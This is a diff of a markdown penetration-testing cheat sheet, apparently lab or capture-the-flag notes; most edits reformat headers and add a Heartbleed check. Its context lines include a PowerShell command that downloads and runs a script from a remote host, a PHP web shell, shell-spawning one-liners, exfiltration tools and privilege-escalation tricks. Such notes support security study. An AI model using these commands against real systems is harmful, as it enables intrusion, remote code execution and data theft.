@@ -13,28 +13,28 @@ Authentication Bypass - https://www.exploit-db.com/exploits/19092
 
 
 
-__Privilege Escalation__
+## Privilege Escalation
 ```
 motd PAM - Verify PAM version with dpkg -l
 ```
 
-__Exfiltration__
+## Exfiltration
 ```
 wget
 curl
 base64 encode file, copy contents, then paste where needed
 ```
-__Windows MISC__
+## Windows MISC
 ```
 Windows powershell version of wget ex >> echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')
 Full command to download and run file >> echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1') | powershell -noprofile -
 ```
 
-__Linux MISC__
+## Linux MISC
 ```
 Linux uses "magic bytes", which are the first few bytes in a file, to determine the file type. Useful for changing the mime type
 ```
-__CMS Info__
+## CMS Info 
 ```sh
 Drupal
    Default files:
@@ -47,7 +47,7 @@ Wordpress
    >> wp-admin (DIR)
 ```
 
-__Password Cracking__
+## Password Cracking
 * John the ripper
 ```sh
 john -h
@@ -56,7 +56,7 @@ john --wordlist= pword.txt
 ```
 
 
-__Local Enumeration on Target Machine__
+## Local Enumeration on Target Machine
 
 Windows
 ```sh
@@ -88,7 +88,7 @@ sudo vi » open any file as root
 sudo nano » open any file as root
 ```
 
-__Scripts to find world writable directories/files__
+## Scripts to find world writable directories/files 
 * World writable directories:
 ```sh
 find / \( -wholename '/home/homedir*' -prune \) -o \( -type d -perm -0002 \) -exec ls -ld '{}' ';' 2>/dev/null | grep -v root
@@ -106,14 +106,14 @@ find /etc -perm -2 -type f 2>/dev/null
 find / -writable -type d 2>/dev/null
 ```
 
-__Web Servers__
+## Web Servers
 * Nikto » Web Server assessment tool to locate vulnerabilities. 
 ```sh
 nikto -h [target ip][optional: port] » Default is port 80
 ```
 * Joomla, Wordpress, and other web dev apps often hold credentials in plain text in php files such as configuration.php
 
-__Spawning TTY Shell__
+## Spawning TTY Shell
 ```
 python -c 'import pty; pty.spawn("/bin/sh")'
 echo os.system('/bin/bash')
@@ -126,7 +126,7 @@ From within nmap -> !sh
 From within vi -> :!bash
 ```
 
-__PHP Web Shell__
+## PHP Web Shell
 ```php
 <?php echo shell_exec($_GET['cmd']); ?>
 
@@ -146,7 +146,7 @@ EOD;
 
 ```
 
-__Reverse Shells__
+## Reverse Shells
 
 _/dev/shm/ is a good place to save these files on target machine. Stores on RAM_
 * bash
@@ -189,7 +189,7 @@ p.waitFor()
 pentest monkey
 python-pty-shells
 ```
-__Metasploit search tips__
+## Metasploit search tips
 * "search help"
 * Can use keywords. Ex: "search type:exploits"
 * search the metasploit db for exploits. Can be narrowed down to the specific system you are trying to compromise. After an exploit is chosen, choose the appropriate payload. The best option is to establish a reverse shell. If using an exploit not on Metasploit, you need to set up a multi handler to listen for the response (metasploit automatically does this) Order of recommended payloads is:
@@ -212,16 +212,17 @@ __Metasploit search tips__
   * Payloads: Payload attached to exploit
   * Post: Programs to use after establishing shell
 
-__Exploit-db__
+## Exploit-db
 * searchploit » Show options
 * searchsploit -u » update database
 * searchploit [term]
 
 
-__Meterpreter__
+## Meterpreter
 * type "shell" to drop to native shell
 
-__nmap__  - used for host discovery on local network
+## nmap  
+- used for host discovery on local network
 ```sh
 nmap -sC -sV -oA nmap [target host] » IPPsec preferred flags for scanning
 nmap  -sn [ip network/CIDR] » Host discovery ping scan
@@ -236,12 +237,17 @@ nmap -sU -sS -p U:137-139,T:137-139,445 [target host]
 nmap --script=[scriptname] [target host] » executes scripts
 nmap -vv -Pn --script [key words] [target ip] - scans target for vulnerabilities based on key words
 ```
-__For SMB exploits (ports 135, 139, 445):__
+## Exploits/Bugs/Vulns
+__SMB (ports 135, 139, 445)__
 *  enum4linux [target host] » Enumeration
 *  nmap -vv -Pn --script smb-vuln* [target ip] » returns known vulnerabilities with system
 *  Search metasploit for scripts for those vulnerabilities
 *  Add payloads » use show payloads in metasploit, reverse tcp shell is most reliable
 *  Connect with smbclient (need to escape \\)
+
+__Heartblead__
+* Older versions of Ubuntu and Apache servers are vulnerable
+* can check with nmap --script vuln [ip] or ssylyze --heartbleed [ip]
 ```
 smbclient \\\\[ip]\\folder (usually share)
 ```
